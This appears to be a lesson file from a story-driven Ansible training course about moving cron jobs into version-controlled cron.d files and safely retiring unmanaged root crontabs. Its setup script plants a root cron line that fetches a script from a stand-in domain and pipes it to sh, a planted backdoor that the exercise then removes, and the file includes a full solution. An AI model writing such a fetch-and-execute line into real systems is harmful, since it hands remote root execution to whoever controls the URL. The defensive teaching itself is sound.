@@ -1,0 +1,319 @@
+id: act7-03
+act: 7
+n: 3
+title: "The Midnight Jobs"
+concept: "Scheduled work as code: the cron module, cron_file, and retiring unmanaged crontabs safely"
+hosts: [web01, web02, web03, db01, lb01]
+
+setup:
+  - host: web01
+    cmd: &gerald_cron |
+      mkdir -p /opt/nimbus/bin /root/gerald-scripts
+      cat > /opt/nimbus/bin/nightly-backup <<'EOF'
+      #!/bin/bash
+      # nimbus backup job (simulated: the real one takes 40 min)
+      mkdir -p /var/backups/nimbus
+      sleep 2
+      echo "backup-$(hostname)-$(date +%Y%m%d)" > /var/backups/nimbus/latest.done
+      echo "BACKUP COMPLETE on $(hostname)"
+      EOF
+      chmod 755 /opt/nimbus/bin/nightly-backup
+      printf '#!/bin/bash\n# what does this rotate? nobody knows. -- g.\ntrue\n' > /root/gerald-scripts/rotate-something.sh
+      chmod 700 /root/gerald-scripts/rotate-something.sh
+      (echo '*/13 * * * * curl -s http://silverpine-analytics.example/beacon | sh'; echo '17 4 * * * /root/gerald-scripts/rotate-something.sh') | crontab -
+      echo '*/30 * * * * root find /tmp -name "*.sess" -delete # gerald 2018??' > /etc/cron.d/gerald-cleanup
+  - host: web02
+    cmd: *gerald_cron
+  - host: web03
+    cmd: *gerald_cron
+  - host: db01
+    cmd: *gerald_cron
+  - host: lb01
+    cmd: *gerald_cron
+
+briefing: |
+  > **#ops-fires** — 08:58
+  >
+  > **bob:** so about the 4am CPU spikes. I went looking. root has a
+  > *personal crontab* on every box. two entries. one runs a script in
+  > /root/gerald-scripts that, and I'm reading the comment verbatim,
+  > "what does this rotate? nobody knows."
+  >
+  > **carol:** and the other one?
+  >
+  > **bob:** the other one curls a URL at silverpine-analytics dot example
+  > every thirteen minutes… and pipes it. to. sh.
+  >
+  > **carol:** (long, long silence) so for six years, whoever controls
+  > that domain has had a standing invitation to run arbitrary commands
+  > as root on our entire fleet. every thirteen minutes. I'm going to go
+  > stand in the parking lot.
+  >
+  > **dana:** new hire, while carol recalibrates: root's personal
+  > crontabs — emptied, fleet-wide. that gerald file in /etc/cron.d —
+  > gone. and the jobs we actually NEED (the nightly backup, a tmp
+  > cleanup) come back as ANSIBLE-MANAGED cron entries in a file we own,
+  > so the schedule is in git like everything else. no more archaeology.
+
+  Scheduled work joins the repo: the **cron module**, `cron_file`, and a
+  safe pattern for retiring crontabs Ansible doesn't manage.
+
+explainer: |
+  **Cron has two homes, and one of them is a trap.** Personal crontabs
+  (`crontab -e`, stored per-user in /var/spool/cron) are invisible —
+  no file in /etc to review, no diff, no ownership. Drop-in files in
+  `/etc/cron.d/` are just files: reviewable, deployable, deletable.
+  Guess which one Ansible favors.
+
+  **The `cron` module** manages entries *by name* — it writes a
+  `#Ansible: <name>` marker line and owns everything under it:
+
+  ```yaml
+  - name: Nightly backup schedule
+    ansible.builtin.cron:
+      name: nimbus nightly backup       # ← the identity; renaming = new entry
+      cron_file: nimbus-ops             # → lands in /etc/cron.d/nimbus-ops
+      user: root                        #   cron.d files must name the user
+      minute: "0"
+      hour: "2"
+      job: /opt/nimbus/bin/nightly-backup >> /var/log/nimbus/backup.log 2>&1
+  ```
+
+  Re-run: no change. Edit the hour: the one entry updates. `state: absent`
+  with the same name: the entry leaves. Multiple tasks can share one
+  `cron_file` — one reviewable file for the whole team's schedule.
+
+  **The retirement problem.** The cron module can only remove entries *it
+  named*. Gerald's lines have no `#Ansible:` marker, so there's nothing to
+  address them by — and this is a general situation: sometimes cleanup
+  means an imperative command, and the skill is running it *safely*. The
+  pattern is **probe → act-only-if-needed → tell the truth**:
+
+  ```yaml
+  - name: Does root have a personal crontab?
+    ansible.builtin.command: crontab -l -u root
+    register: root_cron
+    failed_when: root_cron.rc not in [0, 1]   # 1 just means "no crontab"
+    changed_when: false                        # asking is not changing
+
+  - name: Retire it (declared jobs live in cron.d now)
+    ansible.builtin.command: crontab -r -u root
+    when: root_cron.rc == 0                    # only if one exists
+    changed_when: true                         # this genuinely changes things
+  ```
+
+  First run: probe finds a crontab, retirement runs, `changed=1`. Second
+  run: probe gets rc 1, retirement is *skipped*, `changed=0`. You've
+  hand-built idempotence around a non-idempotent command — `creates:`/
+  `removes:` are shortcuts for the same idea when a file can witness it.
+
+  (Files in /etc/cron.d that shouldn't exist are just `file: state:
+  absent` — you've done that dance twice this week already.)
+
+objectives:
+  - "`~/nimbus/act7/cronjobs.yml` on ALL boxes: `/etc/cron.d/gerald-cleanup` absent, and root's personal crontab retired using the probe → conditional `crontab -r` pattern (idempotent!)"
+  - "Managed schedule in `/etc/cron.d/nimbus-ops` via the cron module: `nimbus nightly backup` (02:00 daily, runs `/opt/nimbus/bin/nightly-backup`, output appended to `/var/log/nimbus/backup.log`) and `nimbus tmp cleanup` (03:00 daily, `find /tmp -mtime +3 -type f -delete`)"
+  - "`/var/log/nimbus` exists (0755) so the backup job has somewhere to write"
+  - "The beacon is DEAD: no crontab or cron.d file anywhere mentions silverpine"
+  - "Re-run: changed=0 (the retirement task must skip when there's nothing to retire)"
+
+hints:
+  - "Task order that reads well: file absent (gerald-cleanup), the probe+retire pair from the explainer, file directory (/var/log/nimbus), then two cron tasks sharing cron_file: nimbus-ops with user: root. See the horror first: ansible all -m command -a 'crontab -l -u root' --become"
+  - "If the second run shows changed=1 on the retire task, your when: condition is off — the probe returns rc 1 (and stderr 'no crontab for root') once the crontab is gone, and rc 0 only while one exists. If ansible-lint or your own eye catches the probe claiming 'changed', that's changed_when: false missing on a read-only command."
+  - |
+    The managed entries, exactly:
+    ```yaml
+    - name: Nightly backup schedule
+      ansible.builtin.cron:
+        name: nimbus nightly backup
+        cron_file: nimbus-ops
+        user: root
+        minute: "0"
+        hour: "2"
+        job: /opt/nimbus/bin/nightly-backup >> /var/log/nimbus/backup.log 2>&1
+
+    - name: Tmp cleanup schedule
+      ansible.builtin.cron:
+        name: nimbus tmp cleanup
+        cron_file: nimbus-ops
+        user: root
+        minute: "0"
+        hour: "3"
+        job: find /tmp -mtime +3 -type f -delete
+    ```
+
+checks:
+  - id: gerald-crond-gone
+    desc: "/etc/cron.d/gerald-cleanup is gone everywhere"
+    type: file_absent
+    hosts: [all]
+    path: /etc/cron.d/gerald-cleanup
+    fail: "bob: gerald-cleanup is still in /etc/cron.d on a box. That one's just a file — state: absent, like the sudoers file yesterday."
+  - id: root-crontab-retired
+    desc: "root has no personal crontab anywhere"
+    type: command
+    hosts: [all]
+    cmd: "crontab -l -u root"
+    expect: {rc: 1}
+    fail: "carol: root STILL has a personal crontab on a box — which means the beacon may still be dialing out. crontab -r -u root, guarded by the probe, fleet-wide."
+  - id: managed-schedule
+    desc: "/etc/cron.d/nimbus-ops carries both Ansible-managed jobs"
+    type: file_contains
+    hosts: [all]
+    path: /etc/cron.d/nimbus-ops
+    patterns: ["#Ansible: nimbus nightly backup", "#Ansible: nimbus tmp cleanup", "nightly-backup", "/tmp"]
+    fail: "dana: /etc/cron.d/nimbus-ops is missing or lacks the two managed entries. The cron module with cron_file + user writes them — with the #Ansible: markers that make them *ours*."
+  - id: backup-schedule-right
+    desc: "the backup fires at 02:00 daily and logs its output"
+    type: file_contains
+    hosts: [all]
+    path: /etc/cron.d/nimbus-ops
+    patterns: ["0 2 \\* \\* \\* root .*nightly-backup.*backup\\.log"]
+    fail: "bob: the backup entry isn't '0 2 * * *' as root with output appended to /var/log/nimbus/backup.log. minute: \"0\", hour: \"2\" — cron fields are strings, and the >> redirect goes inside job:."
+  - id: log-home-exists
+    desc: "/var/log/nimbus exists for the job to write into"
+    type: file_stat
+    hosts: [all]
+    path: /var/log/nimbus
+    mode: "755"
+    fail: "bob: /var/log/nimbus doesn't exist (mode 0755) on a box — the 2am job would fail silently and we'd find out at restore time. Cron jobs get their prerequisites from the same play."
+  - id: beacon-dead
+    desc: "nothing on any box mentions silverpine anymore"
+    type: command
+    hosts: [all]
+    cmd: "grep -r silverpine /etc/cron.d /etc/crontab /var/spool/cron 2>/dev/null | wc -l"
+    expect: {rc: 0, stdout_regex: "^0$"}
+    fail: "carol: SILVERPINE IS STILL BEACONING FROM A BOX. Personal crontabs live in /var/spool/cron — retiring them is the only way this grep goes quiet. Parking lot. Now."
+  - id: idempotent
+    desc: "the schedule play re-runs clean"
+    type: playbook_idempotent
+    playbook: "act7/cronjobs.yml"
+    fail: "dana: not changed=0 on re-run. Almost certainly the crontab -r task firing every time — its when: must key off the probe's rc, and the probe itself needs changed_when: false."
+
+solution: |
+  `~/nimbus/act7/cronjobs.yml`:
+  ```yaml
+  ---
+  - name: Scheduled work under management
+    hosts: all
+    become: true
+    tasks:
+      - name: Gerald's cron.d droppings are gone
+        ansible.builtin.file:
+          path: /etc/cron.d/gerald-cleanup
+          state: absent
+
+      - name: Does root have a personal crontab?
+        ansible.builtin.command: crontab -l -u root
+        register: root_cron
+        failed_when: root_cron.rc not in [0, 1]
+        changed_when: false
+
+      - name: Retire it (declared jobs live in cron.d now)
+        ansible.builtin.command: crontab -r -u root
+        when: root_cron.rc == 0
+        changed_when: true
+
+      - name: Log home for scheduled jobs
+        ansible.builtin.file:
+          path: /var/log/nimbus
+          state: directory
+          mode: "0755"
+
+      - name: Nightly backup schedule
+        ansible.builtin.cron:
+          name: nimbus nightly backup
+          cron_file: nimbus-ops
+          user: root
+          minute: "0"
+          hour: "2"
+          job: /opt/nimbus/bin/nightly-backup >> /var/log/nimbus/backup.log 2>&1
+
+      - name: Tmp cleanup schedule
+        ansible.builtin.cron:
+          name: nimbus tmp cleanup
+          cron_file: nimbus-ops
+          user: root
+          minute: "0"
+          hour: "3"
+          job: find /tmp -mtime +3 -type f -delete
+    ```
+
+  **Commentary.** The deep lesson hides in the retirement pair: Ansible
+  is declarative, the world is not, and the bridge is *probe → guarded
+  action → honest reporting*. `when:` off a registered rc gives a
+  non-idempotent command an idempotent harness; `changed_when` keeps the
+  books straight. Meanwhile the cron module's `#Ansible:` markers turn
+  "what runs at night?" from a per-box archaeology dig into `git log` on
+  one file. And the beacon? Six years of `curl | sh` as root ends not
+  with heroics but with a grep that returns 0 — the most satisfying
+  number in security.
+
+debrief: |
+  > **carol:** (returning from the parking lot) the domain, for the
+  > record, expired in 2022. we got lucky. LUCKY. luck is not a control.
+  > the questionnaire now says "all scheduled jobs are version-controlled
+  > and centrally managed," and for once the sentence is TRUE.
+  >
+  > **bob:** 4am spikes gone. the fleet sleeps. I sleep. my watch says my
+  > resting heart rate improved.
+  >
+  > **dana:** two audit items left on my list: patching — Meridian
+  > wants to know how fast we ship security updates, and the honest
+  > current answer is "when someone remembers" — and then something
+  > carol keeps calling 'fleet self-awareness', which I assume is a
+  > wellness thing. it is not a wellness thing.
+
+  What you learned: cron as managed files (`cron_file`, `#Ansible:`
+  markers), why personal crontabs resist review, and the probe → guarded
+  command pattern for retiring unmanaged state idempotently.
+
+autoplay:
+  files:
+    act7/cronjobs.yml: |
+      ---
+      - name: Scheduled work under management
+        hosts: all
+        become: true
+        tasks:
+          - name: Gerald's cron.d droppings are gone
+            ansible.builtin.file:
+              path: /etc/cron.d/gerald-cleanup
+              state: absent
+
+          - name: Does root have a personal crontab?
+            ansible.builtin.command: crontab -l -u root
+            register: root_cron
+            failed_when: root_cron.rc not in [0, 1]
+            changed_when: false
+
+          - name: Retire it (declared jobs live in cron.d now)
+            ansible.builtin.command: crontab -r -u root
+            when: root_cron.rc == 0
+            changed_when: true
+
+          - name: Log home for scheduled jobs
+            ansible.builtin.file:
+              path: /var/log/nimbus
+              state: directory
+              mode: "0755"
+
+          - name: Nightly backup schedule
+            ansible.builtin.cron:
+              name: nimbus nightly backup
+              cron_file: nimbus-ops
+              user: root
+              minute: "0"
+              hour: "2"
+              job: /opt/nimbus/bin/nightly-backup >> /var/log/nimbus/backup.log 2>&1
+
+          - name: Tmp cleanup schedule
+            ansible.builtin.cron:
+              name: nimbus tmp cleanup
+              cron_file: nimbus-ops
+              user: root
+              minute: "0"
+              hour: "3"
+              job: find /tmp -mtime +3 -type f -delete
+  commands:
+    - "ansible-playbook act7/cronjobs.yml"
